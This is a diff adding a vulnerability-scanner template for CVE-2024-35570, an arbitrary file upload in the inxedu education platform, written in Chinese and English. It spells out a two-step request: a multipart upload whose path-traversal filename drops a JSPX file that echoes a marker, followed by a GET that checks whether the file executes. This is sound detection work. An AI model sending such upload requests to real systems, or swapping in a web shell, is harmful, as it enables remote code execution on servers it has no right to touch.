@@ -1,0 +1,94 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-yinke-gok4-upload-rce
+CVEId: CVE-2024-35570
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: POST
+      Url: /image/gok4?&param=image&fileType=jpg,gif,png,jpeg,jspx&pressText=undefined
+      Headers: 'Content-Type: multipart/form-data; boundary=TssPocYk1'
+      PostData: "--TssPocYk1\r\nContent-Disposition: form-data; name=\"uploadfile\"; filename=\"../../../../ts7f3a9c2e8b1d4p6.jspx\"\r\nContent-Type: image/jpeg\r\n\r\n<jsp:root xmlns:jsp=\"http://java.sun.com/JSP/Page\" version=\"2.0\"><jsp:directive.page contentType=\"text/html\"/><jsp:scriptlet>out.print(\"ts7f3a9c2e8b1d4p6\");</jsp:scriptlet></jsp:root>\r\n--TssPocYk1--\r\n"
+      AdditionalParams: ""
+      Remark: fileType 允许 jspx 且 filename 可 ../ 穿越，向 Web 根写入只回显标记的 jspx 探针
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.jspx
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取探针文件，验证标记回显
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: 因酷
+Lang:
+    - java
+Tags:
+    - upload
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 因酷教育平台 image/gok4 任意文件上传（取回验证）
+        Description: |
+            因酷（inxedu）教育平台 /image/gok4 上传接口的 fileType 参数允许 jspx，且 filename
+            可 ../ 穿越控制落盘路径，jspx 会被 JSP 引擎解析执行（CVE-2024-35570）。
+            判定依据（两步取回验证）：第 1 步上传只输出探测标记 ts7f3a9c2e8b1d4p6 的 jspx 探针，
+            第 2 步 GET /ts7f3a9c2e8b1d4p6.jspx；只有文件真的被解析执行、响应包含标记才判定漏洞，
+            单纯上传成功不算，误报率极低。
+            已知边界：需目标容器启用 jspx 解析（Tomcat 默认支持）；探针为无危害回显文件。
+        Solution: |
+            升级因酷官方修复版本；fileType 禁止 jspx/jsp，filename 过滤路径分隔符。
+        AffectedProducts: ""
+    en:
+        Name: inxedu Education Platform image/gok4 Arbitrary File Upload (Fetch-back Verify)
+        Description: |
+            The /image/gok4 upload endpoint of the inxedu education platform permits jspx in fileType and
+            ../ traversal in filename, so dropped jspx files are parsed by the JSP engine (CVE-2024-35570).
+            Detection (two-step fetch-back): step 1 uploads a jspx probe that only prints the marker
+            ts7f3a9c2e8b1d4p6, step 2 GETs /ts7f3a9c2e8b1d4p6.jspx; a hit requires the file to actually
+            execute and echo the marker.
+            Known limits: requires the container to parse jspx (Tomcat default); the probe is a harmless
+            echo file.
+        Solution: |
+            Apply the inxedu patch; disallow jspx/jsp in fileType and reject path separators in filename.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
